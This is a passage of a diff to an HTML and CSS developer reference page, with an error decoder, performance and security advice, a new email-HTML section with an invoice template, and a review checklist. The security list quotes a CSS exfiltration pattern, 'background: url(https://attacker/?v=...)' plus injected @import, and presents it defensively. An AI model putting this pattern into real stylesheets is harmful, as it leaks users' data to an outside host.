with non-unique id</code></td><td>Duplicate <code>id</code>, so <code>label for</code>, <code>aria-*</code> and <code>getElementById</code> hit the wrong node</td><td>Make ids unique; use classes for styling</td></tr><tr><td><code>An invalid form control with name=&#x27;x&#x27; is not focusable</code></td><td>A hidden or <code>display:none</code> field is <code>required</code>, so submit is blocked silently</td><td>Drop <code>required</code>, or hide with a technique that keeps it focusable</td></tr><tr><td><code>stylelint: Unexpected unknown property &quot;colr&quot;</code></td><td>Typo the browser silently drops</td><td>Fix the property name</td></tr><tr><td><code>html-validate: &lt;div&gt; is not permitted as child of &lt;ul&gt;</code></td><td>Invalid content model, restructured by the parser</td><td>Use <code>&lt;li&gt;</code>, or change the parent</td></tr><tr><td><code>The resource ... was preloaded using link preload but not used</code></td><td>Preload hint for something the page never uses</td><td>Remove the preload; it competes for bandwidth</td></tr><tr><td><code>Font from origin ... has been blocked ... CORS</code></td><td>Webfont fetched cross-origin without CORS headers</td><td>Serve fonts from the same origin or add <code>Access-Control-Allow-Origin</code></td></tr><tr><td><code>Failed to execute &#x27;appendChild&#x27; on &#x27;Node&#x27;</code></td><td>The parent is <code>null</code> — the script ran before the element existed</td><td>Move the script to the end, use <code>defer</code>, or wait for <code>DOMContentLoaded</code></td></tr></tbody></table></div>
 <h2 id="performance">Performance</h2>
@@ -259,11 +423,50 @@ document.documentElement.scrollWidth &gt; document.documentElement.clientWidth; 
 <p>A common waste of time is optimising selector performance — &quot;deep selectors are slow&quot; — on a modern engine that matches right to left and treats selector cost as noise beside network and layout. Minifying a 12 KB stylesheet, hand-ordering properties for the parser, or pre-emptively adding <code>will-change</code> everywhere are the same category of work: <code>will-change</code> promotes layers, which raises memory and paint cost instead of lowering it. The other reliable waste is optimising a lab score: a 100 on Lighthouse with a 6-second TTFB on real devices is a worse page than a 92 with a fast server.</p>
 <h2 id="security">Security</h2>
 <ul><li><strong><code>innerHTML</code> with untrusted data</strong> is the standard XSS entry point. Use <code>textContent</code>, and a maintained sanitizer only when HTML genuinely must be preserved; enable Trusted Types so the assignment cannot happen at all.</li><li><strong>No Content-Security-Policy</strong> lets any injected string execute. Ship a policy with nonces or hashes and no <code>unsafe-inline</code>; a CSP is the difference between a reflected string and a breach. Remember that an inline <code>style=&quot;...&quot;</code> attribute needs <code>style-src &#x27;unsafe-inline&#x27;</code> or a hash — which is one more reason styles belong in a stylesheet.</li><li><strong>Third-party CSS or JS from a CDN without <code>integrity</code></strong> is a supply-chain hole — whoever controls the CDN controls your origin. Add Subresource Integrity plus <code>crossorigin</code>, or self-host.</li><li><strong><code>target=&quot;_blank&quot;</code> without <code>rel=&quot;noopener&quot;</code></strong> lets the opened page rewrite yours through <code>window.opener</code>. Modern browsers imply it, but state it for older ones and for <code>noopener</code>&#x27;s sibling <code>noreferrer</code>.</li><li><strong>CSS injection from user-controlled style values</strong> is real exfiltration: a <code>background: url(https://attacker/?v=...)</code> or an injected <code>@import</code> leaks data and can restyle a login form. Never interpolate user input into a stylesheet; restrict it to a validated allowlist of tokens.</li><li><strong>No <code>frame-ancestors</code> / <code>X-Frame-Options</code></strong> allows clickjacking — your page framed invisibly under a decoy. Send <code>frame-ancestors &#x27;none&#x27;</code> unless embedding is a feature.</li><li><strong><code>postMessage</code> without an origin check</strong> accepts commands from any frame. Always compare <code>event.origin</code> against an allowlist before acting on <code>event.data</code>.</li><li><strong>Sensitive fields without <code>autocomplete</code> hints and a form posting over HTTP</strong> leak credentials to the network and to the password manager. Use <code>autocomplete=&quot;current-password&quot;</code>, HTTPS only, and never put tokens in URLs.</li></ul>
+<h2 id="email-html">Email HTML</h2>
+<p>Email is HTML from 2003 running on engines that make 2003 look modern, and it is worth one page in a reference because the same team usually owns it.</p>
+<p>The constraints are load-bearing. Outlook on Windows renders with Word&#x27;s engine: no <code>flex</code>, no <code>grid</code>, unreliable <code>float</code>, no <code>max-width</code> on a <code>div</code>, no <code>background-image</code> without VML. Gmail strips <code>&lt;style&gt;</code> in some contexts and the <code>&lt;head&gt;</code> in others, so styles must be inlined. Many clients ignore <code>rem</code>, <code>@media</code> is unreliable outside a few, and every client has its own dark-mode inversion that rewrites your colours.</p>
+<pre><code>&lt;!doctype html&gt;
+&lt;html lang=&quot;en&quot;&gt;
+&lt;head&gt;
+  &lt;meta charset=&quot;utf-8&quot;&gt;
+  &lt;meta name=&quot;viewport&quot; content=&quot;width=device-width, initial-scale=1&quot;&gt;
+  &lt;title&gt;Your invoice&lt;/title&gt;
+&lt;/head&gt;
+&lt;body style=&quot;margin:0;padding:0;background:#f4f4f5;&quot;&gt;
+  &lt;!-- preheader: the grey line in the inbox list, hidden in the body --&gt;
+  &lt;div style=&quot;display:none;max-height:0;overflow:hidden;opacity:0;&quot;&gt;
+    Invoice 4471 for December is ready to download.
+  &lt;/div&gt;
+
+  &lt;table role=&quot;presentation&quot; width=&quot;100%&quot; cellpadding=&quot;0&quot; cellspacing=&quot;0&quot; border=&quot;0&quot; style=&quot;background:#f4f4f5;&quot;&gt;
+    &lt;tr&gt;&lt;td align=&quot;center&quot; style=&quot;padding:24px 12px;&quot;&gt;
+        &lt;table role=&quot;presentation&quot; width=&quot;600&quot; cellpadding=&quot;0&quot; cellspacing=&quot;0&quot; border=&quot;0&quot;
+               style=&quot;width:600px;max-width:600px;background:#ffffff;border-radius:8px;&quot;&gt;
+          &lt;tr&gt;
+            &lt;td style=&quot;padding:24px;font-family:Arial,Helvetica,sans-serif;font-size:16px;line-height:1.5;color:#18181b;&quot;&gt;
+              &lt;h1 style=&quot;margin:0 0 16px;font-size:22px;&quot;&gt;Invoice 4471&lt;/h1&gt;
+              &lt;p style=&quot;margin:0 0 16px;&quot;&gt;December is ready to download.&lt;/p&gt;
+              &lt;a href=&quot;https://acme.example/invoices/4471&quot; style=&quot;display:inline-block;padding:12px 20px;background:#1d4ed8;color:#fff;text-decoration:none;&quot;&gt;Download the PDF&lt;/a&gt;
+            &lt;/td&gt;
+          &lt;/tr&gt;
+        &lt;/table&gt;
+    &lt;/td&gt;&lt;/tr&gt;
+  &lt;/table&gt;
+&lt;/body&gt;
+&lt;/html&gt;</code></pre>
+<p>Rules that hold across clients: tables for structure with <code>role=&quot;presentation&quot;</code> so the accessibility tree does not announce a layout grid; a fixed 600 px container with <code>width</code> <em>and</em> <code>max-width</code> on the inner table; inline styles on every element that needs one, with a <code>&lt;style&gt;</code> block only as a progressive enhancement for the clients that honour it; absolute <code>https://</code> URLs for every image and link, since there is no base URL; <code>alt</code> text on every image because most clients block images by default; a plain-text alternative that a human wrote; and <code>color</code> plus <code>background-color</code> set together, or dark mode inverts one without the other and the button becomes white on white.</p>
+<p>Conditional comments are the only way to target Outlook, and they are ordinary HTML comments to everyone else:</p>
+<pre><code>&lt;!--[if mso]&gt;
+&lt;table role=&quot;presentation&quot; width=&quot;600&quot;&gt;&lt;tr&gt;&lt;td&gt;
+&lt;![endif]--&gt;</code></pre>
+<p>Test in the real clients, not in a browser: Outlook Windows, Gmail app on Android and iOS, Apple Mail, and one corporate filter. Litmus or Email on Acid batch it; free test accounts do it slowly. &quot;It renders in Chrome&quot; is not a claim about any email client.</p>
+<p>The one structural rule: keep the email template separate from the web template. Sharing a component library across the two means every web change breaks the email, and every email constraint (<code>table</code>, inline styles) infects the site.</p>
 <h2 id="review-checklist">Review checklist</h2>
 <ol><li>Viewport meta present, and the layout survives 360 px wide with no horizontal scroll.</li><li><code>box-sizing: border-box</code> set globally; no fixed <code>height</code> on anything containing text.</li><li>Semantic landmarks and real <code>&lt;button&gt;</code>/<code>&lt;a&gt;</code> elements instead of clickable <code>div</code>s; no interactive element nested inside another.</li><li>Every image has <code>alt</code> and dimensions; every input has a <code>&lt;label for&gt;</code> or <code>aria-label</code>; ids are unique.</li><li>Focus is visible and the tab order matches the visual order; <code>outline</code> is not suppressed without a <code>:focus-visible</code> replacement.</li><li>Contrast checked at 4.5:1 for body text and 3:1 for large text and UI boundaries; no meaning carried by colour alone.</li><li>Specificity is flat and single-class; every <code>!important</code> has a comment saying why; layer order declared once at the top.</li><li><code>prefers-reduced-motion</code> respected; animations touch only <code>transform</code> and <code>opacity</code>.</li><li>No <code>innerHTML</code> with data that came from a user, a URL or an API; CSP present and not <code>unsafe-inline</code>.</li><li>Fonts and images are sized, subset and lazy where appropriate — no layout shift on load.</li><li>Logical properties used for anything directional, so RTL does not need a second stylesheet.</li><li>Markup validates, and any validator warning that was deliberately ignored is explained in the diff.</li><li>Every page works with JavaScript disabled for its content and navigation, or the failure is deliberate and documented; a print stylesheet exists where printing is likely, with <code>break-inside: avoid</code> on cards and tables.</li></ol>
 <h2 id="primary-sources-and-version-checks">Primary sources and version checks</h2>
 <ul><li><a href="https://html.spec.whatwg.org/multipage/">WHATWG HTML Living Standard</a></li><li><a href="https://developer.mozilla.org/en-US/docs/Web/HTML">MDN HTML reference</a></li><li><a href="https://developer.mozilla.org/en-US/docs/Web/CSS">MDN CSS reference</a></li><li><a href="https://drafts.csswg.org/css-cascade-5/">CSS Cascading and Inheritance Level 5</a></li><li><a href="https://drafts.csswg.org/css-contain-3/">CSS Containment Module Level 3 — container queries</a></li><li><a href="https://www.w3.org/TR/WCAG22/">W3C WCAG 2.2 Recommendation</a></li><li><a href="https://web-platform-dx.github.io/web-features/">web-platform-dx Baseline status</a></li></ul></div>
-  <aside class="toc" aria-label="On this page"><p class="toc-title">On this page</p><a href="#snapshot">Snapshot</a><a href="#language-tour">Language tour</a><a href="#project-structure">Project structure</a><a href="#toolchain">Toolchain</a><a href="#idioms-that-matter">Idioms that matter</a><a href="#common-tasks-with-code">Common tasks, with code</a><a href="#layout-and-the-cascade-in-practice">Layout and the cascade in practice</a><a href="#accessibility-basics">Accessibility basics</a><a href="#top-defects">Top defects</a><a href="#debugging">Debugging</a><a href="#error-decoder">Error decoder</a><a href="#performance">Performance</a><a href="#security">Security</a><a href="#review-checklist">Review checklist</a><a href="#primary-sources-and-version-checks">Primary sources and version checks</a></aside>
+  <aside class="toc" aria-label="On this page"><p class="toc-title">On this page</p><a href="#snapshot">Snapshot</a><a href="#language-tour">Language tour</a><a href="#project-structure">Project structure</a><a href="#toolchain">Toolchain</a><a href="#idioms-that-matter">Idioms that matter</a><a href="#common-tasks-with-code">Common tasks, with code</a><a href="#forms-validation-and-the-constraint-api">Forms, validation and the constraint API</a><a href="#layout-and-the-cascade-in-practice">Layout and the cascade in practice</a><a href="#progressive-enhancement-and-browser-support">Progressive enhancement and browser support</a><a href="#accessibility-basics">Accessibility basics</a><a href="#top-defects">Top defects</a><a href="#debugging">Debugging</a><a href="#error-decoder">Error decoder</a><a href="#performance">Performance</a><a href="#security">Security</a><a href="#email-html">Email HTML</a><a href="#review-checklist">Review checklist</a><a href="#primary-sources-and-version-checks">Primary sources and version checks</a></aside>
 </section>
 <section class="wrap"><nav class="pager" aria-label="Previous and next language"><a class="prev" href="haxe.html">← Haxe</a><a class="next" href="java.html">Java →</a></nav></section>
 </main>
